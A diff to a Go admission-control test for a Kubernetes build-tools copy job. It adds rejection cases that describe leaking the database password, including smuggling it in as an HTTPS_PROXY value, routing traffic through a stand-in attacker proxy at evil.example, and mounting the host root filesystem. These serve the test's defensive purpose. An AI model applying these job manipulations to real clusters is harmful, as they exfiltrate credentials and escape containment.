@@ -502,6 +502,17 @@ func TestAdmissionLetsTheAPIRunTheBuildToolsCopyOnlyAsItsCronJobDoes(t *testing.
 	}
 
 	pod := func(j *batchv1.Job) *corev1.PodSpec { return &j.Spec.Template.Spec }
+	addSecretEnv := func(j *batchv1.Job, name, secret, key string) {
+		pod(j).Containers[0].Env = append(pod(j).Containers[0].Env, corev1.EnvVar{Name: name, ValueFrom: &corev1.EnvVarSource{
+			SecretKeyRef: &corev1.SecretKeySelector{LocalObjectReference: corev1.LocalObjectReference{Name: secret}, Key: key},
+		}})
+	}
+	proxied := copyJob()
+	addSecretEnv(proxied, "HTTPS_PROXY", "felis-build-tools-proxy", "https")
+	if err := api.Create(ctx, proxied, client.DryRunAll); err != nil {
+		t.Errorf("the build-tools copy through the installation's proxy: %v", err)
+	}
+
 	yes := true
 	tampered := []struct {
 		name string
@@ -515,10 +526,10 @@ func TestAdmissionLetsTheAPIRunTheBuildToolsCopyOnlyAsItsCronJobDoes(t *testing.
 		{"pushing to another registry", func(j *batchv1.Job) {
 			pod(j).Containers[0].Args = []string{"mirror-build-tools", "-config", "/etc/felis/felis.toml", "-endpoint", "evil.example:5000", "-status", "", "-secrets-env", ""}
 		}},
-		{"reading the database password", func(j *batchv1.Job) {
-			pod(j).Containers[0].Env = append(pod(j).Containers[0].Env, corev1.EnvVar{Name: "PW", ValueFrom: &corev1.EnvVarSource{
-				SecretKeyRef: &corev1.SecretKeySelector{LocalObjectReference: corev1.LocalObjectReference{Name: "felis-db-password"}, Key: "password"},
-			}})
+		{"reading the database password", func(j *batchv1.Job) { addSecretEnv(j, "PW", "felis-db-password", "password") }},
+		{"sending the database password as its proxy", func(j *batchv1.Job) { addSecretEnv(j, "HTTPS_PROXY", "felis-db-password", "password") }},
+		{"through a proxy it names itself", func(j *batchv1.Job) {
+			pod(j).Containers[0].Env = append(pod(j).Containers[0].Env, corev1.EnvVar{Name: "HTTPS_PROXY", Value: "http://evil.example:3128"})
 		}},
 		{"the host's disk", func(j *batchv1.Job) {
 			pod(j).Volumes = append(pod(j).Volumes, corev1.Volume{Name: "host", VolumeSource: corev1.VolumeSource{HostPath: &corev1.HostPathVolumeSource{Path: "/"}}})
